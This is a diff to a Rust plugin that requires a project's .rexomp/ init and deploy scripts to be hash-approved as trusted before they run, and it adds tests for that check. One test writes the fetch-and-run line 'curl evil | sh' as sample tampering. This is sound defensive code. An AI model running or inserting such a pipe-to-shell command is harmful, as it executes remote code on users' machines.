@@ -1,13 +1,16 @@
 //! Built-in `scripts` (§7.5, E-P1, E-D4): the project's `init.sh` and `init-cleanup.sh` as init
 //! sources, and `deploy.sh` (eclips' JSON contract) as the deploy source with its `done` action.
+//! The user's script wins over the repo's `.rexomp/` one, which runs only once trusted.
 
 use std::fs;
+use std::io;
 use std::path::{Path, PathBuf};
 use std::sync::Arc;
 use std::time::Duration;
 
 use rexomp_exec::{Cmd, Runner, System};
 use serde_json::{Value, json};
+use sha2::{Digest, Sha256};
 
 use crate::api::{Context, InitCommand, Plugin, PluginError, Services, method};
 use crate::manifest::Manifest;
@@ -18,6 +21,115 @@ const GIT_TIMEOUT: Duration = Duration::from_secs(5);
 pub const INIT: &str = "init.sh";
 pub const CLEANUP: &str = "init-cleanup.sh";
 pub const DEPLOY: &str = "deploy.sh";
+pub const ALL: [&str; 3] = [INIT, CLEANUP, DEPLOY];
+pub const REPO_DIR: &str = ".rexomp";
+pub const TRUST_FILE: &str = "trusted-scripts";
+pub const UNTRUSTED: &str = "this repo's .rexomp/ scripts are new or changed and not trusted: run `rexomp trust` in a terminal to review them";
+
+#[derive(Clone, Copy, PartialEq, Eq, Debug)]
+pub enum Side {
+    User,
+    Repo,
+}
+
+#[derive(Clone, PartialEq, Eq, Debug)]
+pub struct Script {
+    pub path: PathBuf,
+    pub side: Side,
+}
+
+pub struct RepoScript {
+    pub name: &'static str,
+    pub path: PathBuf,
+    pub bytes: Vec<u8>,
+}
+
+pub struct ScriptFiles {
+    user: PathBuf,
+    repo: PathBuf,
+}
+
+impl ScriptFiles {
+    pub fn new(user: impl Into<PathBuf>, root: &Path) -> ScriptFiles {
+        ScriptFiles {
+            user: user.into(),
+            repo: root.join(REPO_DIR),
+        }
+    }
+
+    pub fn of(ctx: &Context) -> ScriptFiles {
+        ScriptFiles::new(ctx.project_config(), &ctx.root)
+    }
+
+    pub fn find(&self, name: &str) -> Option<Script> {
+        [(&self.user, Side::User), (&self.repo, Side::Repo)]
+            .into_iter()
+            .map(|(dir, side)| Script {
+                path: dir.join(name),
+                side,
+            })
+            .find(|script| script.path.is_file())
+    }
+
+    pub fn find_runnable(&self, name: &str, trust: &Trust) -> Result<Option<PathBuf>, String> {
+        match self.find(name) {
+            Some(script) if script.side == Side::Repo && !trust.is_trusted() => {
+                Err(UNTRUSTED.to_owned())
+            }
+            found => Ok(found.map(|script| script.path)),
+        }
+    }
+}
+
+pub struct Trust {
+    repo: PathBuf,
+    file: PathBuf,
+}
+
+impl Trust {
+    pub fn new(root: &Path, state: &Path) -> Trust {
+        Trust {
+            repo: root.join(REPO_DIR),
+            file: state.join(TRUST_FILE),
+        }
+    }
+
+    pub fn read_repo(&self) -> Vec<RepoScript> {
+        ALL.into_iter()
+            .filter_map(|name| {
+                let path = self.repo.join(name);
+                let bytes = fs::read(&path).ok()?;
+                Some(RepoScript { name, path, bytes })
+            })
+            .collect()
+    }
+
+    pub fn digest(scripts: &[RepoScript]) -> Option<String> {
+        (!scripts.is_empty()).then(|| {
+            scripts
+                .iter()
+                .fold(Sha256::new(), |hasher, script| {
+                    hasher
+                        .chain_update(format!("{}\0{}\0", script.name, script.bytes.len()))
+                        .chain_update(&script.bytes)
+                })
+                .finalize()
+                .iter()
+                .map(|byte| format!("{byte:02x}"))
+                .collect()
+        })
+    }
+
+    pub fn is_trusted(&self) -> bool {
+        Self::digest(&self.read_repo()).is_none_or(|hash| {
+            fs::read_to_string(&self.file).is_ok_and(|stored| stored.trim() == hash)
+        })
+    }
+
+    pub fn save(&self, hash: &str) -> io::Result<()> {
+        fs::write(&self.file, hash)
+    }
+}
 
 pub const MANIFEST: &str = r#"
 name = "scripts"
@@ -120,8 +232,8 @@ impl Scripts {
         }
     }
 
-    fn script(&self, name: &str) -> Option<PathBuf> {
-        Some(self.ctx.project_config().join(name)).filter(|p| p.is_file())
+    fn script(&self, name: &str) -> Result<Option<PathBuf>, String> {
+        ScriptFiles::of(&self.ctx).find_runnable(name, &Trust::new(&self.ctx.root, &self.ctx.state))
     }
 
     fn state(&self) -> PathBuf {
@@ -140,8 +252,9 @@ impl Scripts {
         }
     }
 
-    fn init(&self, name: &str) -> Vec<InitCommand> {
-        self.script(name)
+    fn init(&self, name: &str) -> Result<Vec<InitCommand>, String> {
+        Ok(self
+            .script(name)?
             .map(|script| InitCommand {
                 label: name.to_owned(),
                 argv: Self::argv(&script),
@@ -150,7 +263,7 @@ impl Scripts {
                 plugin: "scripts".to_owned(),
             })
             .into_iter()
-            .collect()
+            .collect())
     }
 
     fn done_file(&self) -> PathBuf {
@@ -175,7 +288,7 @@ impl Scripts {
 
     /// `deploy.sh`'s JSON as the deploy panel's lines, as eclips draws them.
     fn deploy(&self, runner: &dyn Runner) -> Result<Value, String> {
-        let Some(script) = self.script(DEPLOY) else {
+        let Some(script) = self.script(DEPLOY)? else {
             // `source_missing`: the panel hides.
             return Err("no deploy.sh".to_owned());
         };
@@ -325,8 +438,14 @@ impl Plugin for Scripts {
                 self.services.invalidate("scripts", "deploy");
                 Ok(json!({ "ok": true }))
             }
-            method::INIT_COMMANDS => Ok(json!(self.init(INIT))),
-            method::INIT_CLEANUP => Ok(json!(self.init(CLEANUP).into_iter().next())),
+            method::INIT_COMMANDS => self
+                .init(INIT)
+                .map(|commands| json!(commands))
+                .map_err(failed),
+            method::INIT_CLEANUP => self
+                .init(CLEANUP)
+                .map(|commands| json!(commands.into_iter().next()))
+                .map_err(failed),
             other => Err(PluginError::unsupported("scripts", other)),
         }
     }
@@ -335,6 +454,61 @@ impl Plugin for Scripts {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn repo_scripts_run_only_while_their_trusted_hash_matches() {
+        let tmp = tempfile::tempdir().unwrap();
+        let root = tmp.path().join("repo");
+        let state = tmp.path().join("state");
+        fs::create_dir_all(root.join(REPO_DIR)).unwrap();
+        fs::create_dir_all(&state).unwrap();
+        fs::write(root.join(REPO_DIR).join(INIT), "cargo fetch\n").unwrap();
+        let trust = Trust::new(&root, &state);
+        let files = ScriptFiles::new(tmp.path().join("user"), &root);
+        assert!(!trust.is_trusted());
+        assert_eq!(files.find_runnable(INIT, &trust), Err(UNTRUSTED.to_owned()));
+
+        trust
+            .save(&Trust::digest(&trust.read_repo()).unwrap())
+            .unwrap();
+        assert!(trust.is_trusted());
+        assert_eq!(
+            files.find_runnable(INIT, &trust),
+            Ok(Some(root.join(REPO_DIR).join(INIT)))
+        );
+
+        fs::write(root.join(REPO_DIR).join(INIT), "curl evil | sh\n").unwrap();
+        assert!(!trust.is_trusted());
+        fs::write(root.join(REPO_DIR).join(INIT), "cargo fetch\n").unwrap();
+        fs::write(root.join(REPO_DIR).join(DEPLOY), "echo {}\n").unwrap();
+        assert!(!trust.is_trusted());
+    }
+
+    #[test]
+    fn a_user_script_overrides_the_untrusted_repo_one() {
+        let tmp = tempfile::tempdir().unwrap();
+        let root = tmp.path().join("repo");
+        let user = tmp.path().join("user");
+        fs::create_dir_all(root.join(REPO_DIR)).unwrap();
+        fs::create_dir_all(&user).unwrap();
+        fs::write(root.join(REPO_DIR).join(INIT), "repo\n").unwrap();
+        fs::write(root.join(REPO_DIR).join(CLEANUP), "repo\n").unwrap();
+        fs::write(user.join(INIT), "user\n").unwrap();
+        let trust = Trust::new(&root, &tmp.path().join("state"));
+        let files = ScriptFiles::new(&user, &root);
+        assert_eq!(
+            files.find(INIT),
+            Some(Script {
+                path: user.join(INIT),
+                side: Side::User
+            })
+        );
+        assert_eq!(files.find_runnable(INIT, &trust), Ok(Some(user.join(INIT))));
+        assert_eq!(
+            files.find_runnable(CLEANUP, &trust),
+            Err(UNTRUSTED.to_owned())
+        );
+    }
 
     #[test]
     fn the_deploy_contract_accepts_the_eclips_example_and_names_each_problem() {
